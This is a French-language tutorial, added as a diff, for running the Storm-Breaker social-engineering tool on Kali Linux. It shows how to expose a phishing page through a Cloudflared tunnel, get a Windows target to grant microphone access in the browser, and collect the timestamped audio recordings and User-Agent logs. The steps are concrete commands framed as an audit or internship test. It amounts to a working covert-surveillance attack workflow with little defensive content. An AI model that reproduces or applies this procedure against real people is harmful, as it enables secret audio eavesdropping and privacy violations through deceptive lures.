@@ -1,0 +1,50 @@
+Étape 1 : Initialisation de Storm-Breaker sur Kali Linux
+
+Storm-Breaker centralise la configuration des modèles d'ingénierie sociale et la collecte des résultats via une interface d'administration locale.
+
+    Accède au répertoire de l'outil et lance le script principal :
+    Bash
+
+    cd ~/Storm-Breaker
+    python3 st.py
+
+    L'outil démarre et ouvre son panneau d'administration web en local sur le port 2525 (http://localhost:2525).
+
+    Depuis ton Kali, ouvre ton navigateur et connecte-toi à l'interface avec les identifiants par défaut : admin / admin.
+
+Étape 2 : Exposition publique via le tunnel Cloudflared
+
+Puisque la machine cible (Windows) ne peut pas joindre directement l'adresse IP locale de ton Kali, Cloudflared crée un pont sécurisé externe.
+
+    Dans un nouveau terminal, lance le tunnel en ciblant explicitement le port d'écoute de Storm-Breaker :
+    Bash
+
+    cloudflared tunnel --url http://localhost:2525
+
+    Repère dans les lignes de log l'adresse unique générée se terminant par .trycloudflare.com (généralement encadrée dans un bloc de texte).
+
+    Cette URL publique et sécurisée (https://) sert de point d'entrée pour la machine de test.
+
+Étape 3 : Exécution du test sur la machine cible (Windows)
+
+    Prends l'URL Cloudflare générée et saisis-la dans le navigateur de la machine Windows de test.
+
+    Une fois le modèle d'ingénierie sociale chargé et l'interaction validée par l'utilisateur (autorisation d'accès demandée par le navigateur), le flux de données est automatiquement capturé.
+
+Étape 4 : Récupération et Analyse des artefacts sur Kali
+
+Storm-Breaker découpe les captures en continu (toutes les 6 à 7 secondes) sous forme de morceaux audio horodatés.
+
+    Pour analyser ou extraire les fichiers audio .wav enregistrés, rends-toi dans le dossier de stockage de l'application web :
+    Bash
+
+cd ~/Storm-Breaker/storm-web/Web/
+ls -la
+
+Pour visualiser graphiquement les fichiers ou les copier pour ton rapport de stage/mémoire, ouvre le gestionnaire de fichiers à cet endroit exact :
+Bash
+
+thunar .
+
+
+Pense à consulter le fichier sounds.log (cat sounds.log) pour récupérer les métadonnées techniques associées (comme le User-Agent ou l'horodatage précis), ce qui enrichira tes preuves d'audit.
